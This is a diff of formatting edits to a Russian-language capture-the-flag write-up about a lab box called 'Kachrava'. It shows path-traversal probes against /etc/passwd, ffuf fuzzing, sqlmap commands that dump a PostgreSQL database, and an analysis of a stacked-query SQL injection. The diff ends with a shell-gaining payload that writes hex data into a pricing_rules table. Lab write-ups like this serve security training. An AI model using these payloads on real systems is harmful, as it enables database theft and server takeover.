@@ -1,5 +1,5 @@
 ---
-title: "Kachrava"
+# "Kachrava"
 ---
 ![ЕЕЕ](images/image.png)
 
@@ -119,7 +119,7 @@ GET /api/track?page=%2Fbrand&event=pageview&target=body&duration=0 HTTP/1.1
 Сервер вернул код 200 и json `[{"cnt":2,"page":"/../../../etc/passwd"}]`
 Потом я начала убирать значения других параметров, а именно когда `duration=0 ` оствила пустым получила ошибку кодом 500…сервер пал… со следующим сообщением: **`На сервере произошла внутренняя ошибка, из-за которой не удалось выполнить ваш запрос. Возможно, сервер перегружен или в приложении возникла ошибка.`****  **
 
-Далее просто убрала все кроме **`page`**** и **отправила такой запро**с ****`api/track page=’`**** **и сервер пал с 500 ошибкой но с двойными кавычками работал без проблем 
+Далее просто убрала все кроме **`page`**** и **отправила такой запро**с **`api/track page=’`** и сервер пал с 500 ошибкой но с двойными кавычками работал без проблем 
 </p>
 
 В любом случае ето **интересно!**
@@ -152,11 +152,11 @@ ffuf -u "http://10.124.249.25/FUZZ" \
 
 Так если /api/schedules  это просто выгрузка всей таблицы из бд в формате  json массива со объектами `id`, `assignedDriver`, `collectionDate`, `status`, `wasteType`вложеннными `customer` (id, name, address, email, phone, zone) и `preferences` (notes, priority, waste_type, zone)…
 
-А search скорее всего для фильтрации, я попробовала в туда дописать `?q=Значение` ничего не выдало.. Я попробовала изменить `q`  на другие значения, но все равно оно дает пустой результат 
+А search скорее всего для фильтрации, я попробовала в туда дописать `?q=Значение` ничего не выдало.. 
+Я попробовала изменить `q`  на другие значения, но все равно оно дает пустой результат 
 </p>
 
 > 
-
 `/api/schedules/search?q=Matthew
 /api/schedules/search?name=Matthew
 /api/schedules/search?query=Matthew
@@ -165,8 +165,10 @@ ffuf -u "http://10.124.249.25/FUZZ" \
 /api/schedules/search?date=2026-07-31
 /api/schedules/search?id=7
 /api/schedules/search?status=rescheduled`
+>
 
-После долгих ручных переборов стало понятно что `/api/schedules/search?_ПАРАМЕТР_ЗНАЧЕНИЕ` не работает поетому перешла пробовать варинат без `search` а вставкой  такокго параметра **query-параметр для фильтрации **`/api/schedules?wasteType=organic`. ТО есть мы предпологаем что есть некий внутри там фильтрующий сервис и он береь параметр что мы подставляем с определенным значением и ищет его и выводит только совпадающие варианты…просто вот тут у меня получилось вывести только `wasteType=organic`
+</p>
+После долгих ручных переборов стало понятно что `/api/schedules/search?_ПАРАМЕТР_ЗНАЧЕНИЕ` не работает поетому перешла пробовать варинат без `search` ,a вставкой  такокго параметра **query-параметр для фильтрации **`/api/schedules?wasteType=organic`. ТО есть мы предпологаем, что есть некий внутри там фильтрующий сервис и он берет параметр что мы подставляем с определенным значением и ищет его и выводит только совпадающие варианты…просто вот тут у меня получилось вывести только `wasteType=organic`
 
 ![img](images/e839d0c6_image.png)
 
@@ -260,7 +262,7 @@ Sqlmap  показывает только инъекцию типа time-based b
 А пока запускаю sqlmap для дампа бдшки…и вывод: 
 </p>
 
-```php
+```sql
 SELECT table_name FROM information_schema.tables WHERE table_schema='public' [10]:
 [*] cmd_exec
 [*] cmd_out
@@ -280,7 +282,7 @@ SELECT table_name FROM information_schema.tables WHERE table_schema='public' [10
 В общем покапавших в запущенных процессах нашла процесс запущенный от имени суперпользователя..ето **фоновый процесс**, который работает от имени `kachrava ` 
 </p>
 
-`[*] kachrava,, ,1           — ⚠️ СЕАНС ОТ СУПЕРПОЛЬЗОВАТЕЛЯ kachrava!`
+`[*] kachrava,, ,1  — ⚠️ СЕАНС ОТ СУПЕРПОЛЬЗОВАТЕЛЯ kachrava!`
 
 ```php
 back-end DBMS: PostgreSQL
@@ -293,7 +295,7 @@ SELECT usename::text, application_name::text, state::text, count(*)::text FROM p
 
 Ето большой успех далее нужно узать де**тальную информацию о сеансе ****`kachrava`**** (pid, query, state, backend_start) следующей командой **
 
-```php
+```bash
 sqlmap -u "http://10.124.249.25/api/schedules?zone=koramangala" -p zone --batch --dbms=PostgreSQL --technique=U --sql-query="SELECT pid::text, state::text, query::text, backend_start::text, state_change::text, wait_event_type::text, wait_event::text FROM pg_stat_activity WHERE usename='kachrava'"
 ```
 
@@ -307,7 +309,7 @@ SELECT pid::text, state::text, query::text, backend_start::text, state_change::t
 В общем ситуация не понятная пока. Я думаю нужно изучить стркутуру каждой таблицы что тут указано: 
 </p>
 
-```php
+```sql
 [*] cmd_exec
 [*] cmd_out
 [*] customers
@@ -323,7 +325,7 @@ SELECT pid::text, state::text, query::text, backend_start::text, state_change::t
 
 Вывод для `pricing_rules` , в `pricing_rules` есть колонка `rule_data` типа **byte ** это очень подозрительно…бинарные данные в бдшке обычно  файлы, либо сериализованные объекты
 
-```php
+```sql
 [16:54:36] [INFO] fetching SQL SELECT statement query output: 'SELECT column_name::text, data_type::text FROM information_schema.columns WHERE table_name='pricing_rules' ORDER BY ordinal_position'
 SELECT column_name::text, data_type::text FROM information_schema.columns WHERE table_name='pricing_rules' ORDER BY ordinal_position [5]:
 [*] active,boolean
@@ -335,7 +337,7 @@ SELECT column_name::text, data_type::text FROM information_schema.columns WHERE 
 
 Далее `tracking_events`
 
-```php
+```sql
 SELECT column_name::text, data_type::text FROM information_schema.columns WHERE table_name='tracking_events' ORDER BY ordinal_position [6]:
 [*] created_at,timestamp without time zone
 [*] duration_ms,integer
@@ -347,7 +349,7 @@ SELECT column_name::text, data_type::text FROM information_schema.columns WHERE 
 
 И `schedules`
 
-```php
+```sql
 SELECT column_name::text, data_type::text FROM information_schema.columns WHERE table_name='schedules' ORDER BY ordinal_position [7]:
 [*] assigned_driver,text
 [*] collection_date,date
@@ -408,13 +410,14 @@ time curl -s -G "http://10.124.249.25/api/track" \
 
 ![img](images/aaefede3_image.png)
 
-То есть тут не никаких ошибок,  запрос полностью закрывается и на выходе получаем `[{"cnt":777,"page":"test"}]` , ето значит синтаксис запроса корректно закрывается приложением
+
+То есть тут не никаких ошибок,  запрос полностью закрывается и на выходе получаем `[{"cnt":777,"page":"test"}]` , ето значит синтаксис запроса корректно закрывается приложением.
 Обратите внимание, что в полезной нагрузке отсутствует символ комментария (`--`), а замыкающее условие `'CzWs'='CzWs` оставлено без закрывающей кавычки  она подставляется самим приложением, ибо при попытке подставить `--` и `'`  приложение падало 
 </p>
 
 ![img](images/b5f30a7d_image.png)
 
-А при попытке выполнить второй запрос через `;` (`test'; SELECT 1; --`) запрос также ломается и сервер сбрасывает соединение (`000`
+А при попытке выполнить второй запрос через `;` (`test'; SELECT 1; --`) запрос также ломается и сервер сбрасывает соединение (`000`)
 
 ```bash
 curl -s -o /dev/null -w "%{http_code}\n" \
@@ -431,13 +434,13 @@ curl -s -o /dev/null -w "%{http_code}\n" \
 SELECT page, COUNT(*) AS cnt FROM tracking_events WHERE page = 'ВВОД_НАШ' GROUP BY page
 ```
 
-Когда мы ставим `;` или `--`, мы отрезаем этот обязательный `GROUP BY page` от первого `SELECT`, и база сразу выкидывает ошибку. Следующий момент…
+Когда мы ставим `;` или `--`, мы отрезаем этот обязательный `GROUP BY page` от первого `SELECT`, и база сразу выкидывает ошибку. Следующий момент:
 
 #### Почему `page` может, а `zone` нет?
 
 Оба параметра попадают в **разные SQL-запросы. **`page`  контекст `tracking_events` поетому запрос приложения примерно такой:
 
-```txt
+```sql
 SELECT page, COUNT(*) AS cnt
 FROM tracking_events
 WHERE page = '<page>'
@@ -446,16 +449,12 @@ GROUP BY page
 
 Когда  запрос подставляется `page=x' GROUP BY page; UPDATE ...; SELECT ...`:
 
-<ul>
-<li>
-**В ****`tracking_events`**** есть колонка ****`page`** —-`GROUP BY page` синтаксически корректно.
-</li>
-<li>
-`;` разрывает запрос, `UPDATE` выполняется. успешно и дает 200 
-</li>
-</ul>
 
-```txt
+- В `tracking_events` есть колонка **`page`** —-`GROUP BY page` синтаксически корректно.
+- `;` разрывает запрос, `UPDATE` выполняется успешно 
+</li>
+
+```sql
 SELECT page, COUNT(*)
 FROM tracking_events
 WHERE page = 'x' GROUP BY page; UPDATE ...; SELECT ... -- '
@@ -463,10 +462,9 @@ GROUP BY page
 ```
 
 А в `zone` — контекст `schedules` + `customers`
-
 Запрос приложения примерно такой:
 
-```txt
+```sql
 SELECT s.id, s.collection_date, ...
 FROM schedules s
 JOIN customers c ON s.customer_id = c.id
@@ -475,19 +473,19 @@ WHERE s.preferences->>'zone' = '<zone>'
 
 Когда запрос подставляется `zone=koramangala' GROUP BY page; UPDATE ...; SELECT ...`:
 
-```txt
+```sql
 SELECT s.id, ...
 FROM schedules s
 JOIN customers c ON ...
 WHERE s.preferences->>'zone' = 'koramangala' GROUP BY page; UPDATE ...; SELECT ... -- '
 ```
 
-- **В ****`schedules`**** и ****`customers`**** нет колонки ****`page`** — `GROUP BY page` вызывает SQL-ошибку.
-- Запрос падает до `;`, поэтому `UPDATE` **не выполняется и получаем ошибку 500 **
+- В **`schedules`** и **`customers`** нет колонки **`page`** — `GROUP BY page` вызывает SQL-ошибку.
+- Запрос падает до `;`, поэтому `UPDATE` не выполняется и получаем ошибку 500
 
 #### Получение шела!
 
-```php
+```bash
 HEX="ВОТ_СЮДЫ_HEX"
 PAYLOAD="test' GROUP BY page; UPDATE pricing_rules SET rule_data=decode('$HEX','hex'), active=true WHERE id=91337; SELECT 'x' AS page, 1 AS cnt FROM tracking_events WHERE '1'='1' AND page='"
 
